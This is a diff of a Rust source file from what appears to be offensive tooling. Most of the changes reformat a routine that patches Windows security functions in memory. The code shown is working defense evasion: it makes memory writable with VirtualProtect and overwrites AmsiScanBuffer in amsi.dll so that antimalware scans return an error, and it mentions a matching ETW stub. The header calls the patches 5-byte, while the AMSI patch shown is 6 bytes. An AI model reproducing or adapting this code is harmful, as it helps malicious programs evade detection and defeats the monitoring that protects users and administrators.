@@ -1,4 +1,3 @@
-
 // In-process defense evasion: ETW provider stub and AMSI scan stub.
 // Both are 5-byte patches in our own address space; nothing global changes.
 use windows::core::{PCSTR, PCWSTR};
@@ -23,9 +22,18 @@ unsafe fn patch(module: &str, func: &str, bytes: &[u8]) -> bool {
     }
     // Win32 path: reliable on ntdll pages under Wine too (the direct-syscall
     // path trips over Wine's per-thread dispatcher page).
-    use windows::Win32::System::Memory::{VirtualProtect, PAGE_EXECUTE_READWRITE, PAGE_PROTECTION_FLAGS};
+    use windows::Win32::System::Memory::{
+        VirtualProtect, PAGE_EXECUTE_READWRITE, PAGE_PROTECTION_FLAGS,
+    };
     let mut old = PAGE_PROTECTION_FLAGS(0);
-    if VirtualProtect(addr as *const core::ffi::c_void, bytes.len(), PAGE_EXECUTE_READWRITE, &mut old).is_err() {
+    if VirtualProtect(
+        addr as *const core::ffi::c_void,
+        bytes.len(),
+        PAGE_EXECUTE_READWRITE,
+        &mut old,
+    )
+    .is_err()
+    {
         return false;
     }
     let old = old.0;
@@ -36,7 +44,12 @@ unsafe fn patch(module: &str, func: &str, bytes: &[u8]) -> bool {
     // code must stay executable even if the loader reported it non-exec
     let restore = if old & 0x20 != 0 { old } else { old | 0x20 };
     let mut back = PAGE_PROTECTION_FLAGS(0);
-    let _ = VirtualProtect(addr as *const core::ffi::c_void, bytes.len(), PAGE_PROTECTION_FLAGS(restore), &mut back);
+    let _ = VirtualProtect(
+        addr as *const core::ffi::c_void,
+        bytes.len(),
+        PAGE_PROTECTION_FLAGS(restore),
+        &mut back,
+    );
     true
 }
 
@@ -51,7 +64,11 @@ pub fn patch_amsi() -> bool {
     unsafe {
         let n = wide("amsi.dll");
         let _ = windows::Win32::System::LibraryLoader::LoadLibraryW(PCWSTR(n.as_ptr()));
-        patch("amsi.dll", "AmsiScanBuffer", &[0xB8, 0x57, 0x00, 0x07, 0x80, 0xC3])
+        patch(
+            "amsi.dll",
+            "AmsiScanBuffer",
+            &[0xB8, 0x57, 0x00, 0x07, 0x80, 0xC3],
+        )
     }
 }
 
@@ -82,4 +99,3 @@ pub fn report() -> (bool, bool) {
     let b = REPORT.load(std::sync::atomic::Ordering::Relaxed);
     (b & 1 != 0, b & 2 != 0)
 }
-
